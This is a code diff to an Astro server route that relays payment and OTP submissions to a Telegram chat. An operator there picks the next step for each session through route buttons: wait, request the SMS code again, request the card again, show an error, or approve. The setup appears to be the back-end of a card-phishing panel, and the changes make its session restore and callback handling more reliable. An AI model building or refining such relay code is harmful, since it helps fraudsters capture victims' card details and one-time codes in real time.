@@ -2,6 +2,7 @@ export const prerender = false;
 
 import type { APIRoute } from 'astro';
 import { TELEGRAM_BOT_TOKEN, TELEGRAM_CHAT_ID } from 'astro:env/server';
+import { prepareTelegramCallback } from '../../services/telegramCallbackFlow';
 
 type DebugEvent = 'PAYMENT_SUBMIT' | 'OTP_SUBMIT';
 type RouteAction = 'wait' | 'sms' | 'card' | 'sms_error' | 'card_error' | 'approved';
@@ -309,6 +310,11 @@ async function restoreRouteState(sessionId: string) {
   return packed;
 }
 
+async function restoreRouteStateIfUnknown(sessionId: string) {
+  if (sessions.has(sessionId)) return undefined;
+  return restoreRouteState(sessionId);
+}
+
 async function fetchUpdates(token: string, offset?: number) {
   const qs = new URLSearchParams({
     timeout: '0',
@@ -361,7 +367,7 @@ async function sendTelegram(
   if (!chatId) return { sent: false, skipped: 'telegram-env-missing' };
   const sessionId = String(payload.sessionId || '');
   const brand = String(payload.brand || (payload.mockCard as { brand?: string } | undefined)?.brand || 'visa');
-  if (sessionId) await restoreRouteState(sessionId);
+  if (sessionId) await restoreRouteStateIfUnknown(sessionId);
   const session = sessionId ? getSession(sessionId) : undefined;
   const text = formatTelegramMessage(payload);
   const message: Record<string, unknown> = {
@@ -443,16 +449,22 @@ async function handleTelegramCallback(body: Record<string, unknown>) {
   const data = String(source.data || '');
   const match = data.match(/^route:([^:]+):(sms|card|approved):([^:]*)$/);
 
-  await answerTelegramCallback(source.id);
-
-  if (!match) return json({ ok: true, ignored: true });
+  if (!match) {
+    await answerTelegramCallback(source.id);
+    return json({ ok: true, ignored: true });
+  }
 
   const [, rawSessionId, rawAction, rawBrand] = match;
   const sessionId = cleanSessionId(rawSessionId);
   const brand = rawBrand || 'visa';
+  const stateKnown = sessions.has(sessionId);
+  const packed = await prepareTelegramCallback({
+    stateKnown,
+    answerCallback: () => answerTelegramCallback(source.id),
+    stripKeyboard: () => stripTelegramKeyboard(source),
+    restoreState: () => restoreRouteState(sessionId),
+  });
   rememberMessageTarget(sessionId, source);
-  await stripTelegramKeyboard(source);
-  const packed = await restoreRouteState(sessionId);
   if (callbackId && (packed?.callbackId === callbackId || getSession(sessionId).lastCallbackId === callbackId)) {
     return json({ ok: true, sessionId, duplicate: true });
   }
@@ -496,15 +508,16 @@ async function syncTelegramCallbacks() {
 export const GET: APIRoute = async ({ request, url }) => {
   const sessionId = cleanSessionId(url.searchParams.get('sessionId'));
   if (!publicDebugUrl(request)) await syncTelegramCallbacks();
-  const packed = await restoreRouteState(sessionId);
+  const packed = await restoreRouteStateIfUnknown(sessionId);
   const session = getSession(sessionId);
   const decision = session.decision || { action: 'wait' };
   if (decision.action && decision.action !== 'wait') {
-    const latest = await restoreRouteState(sessionId);
-    if (!latest || latest.callbackId === (packed?.callbackId || session.lastCallbackId)) {
-      session.decision = { action: 'wait', brand: decision.brand, updatedAt: new Date().toISOString() };
-      await persistRouteState(sessionId, session.decision, packed?.callbackId || session.lastCallbackId || '');
-    }
+    session.decision = { action: 'wait', brand: decision.brand, updatedAt: new Date().toISOString() };
+    void persistRouteState(
+      sessionId,
+      session.decision,
+      packed?.callbackId || session.lastCallbackId || '',
+    );
   }
   return json({ sessionId, decision });
 };
@@ -531,8 +544,8 @@ export const POST: APIRoute = async ({ request }) => {
   if (!allowed.has(event)) return json({ error: 'Evento debug invalido' }, { status: 400 });
 
   const sessionId = cleanSessionId(body.sessionId);
+  await restoreRouteStateIfUnknown(sessionId);
   const session = getSession(sessionId);
-  await restoreRouteState(sessionId);
   const previousPayload = session.payload;
   const previousMeta = objectValue(previousPayload?.meta);
   const previousMetaOtp = objectValue(previousPayload?.metaOtp);
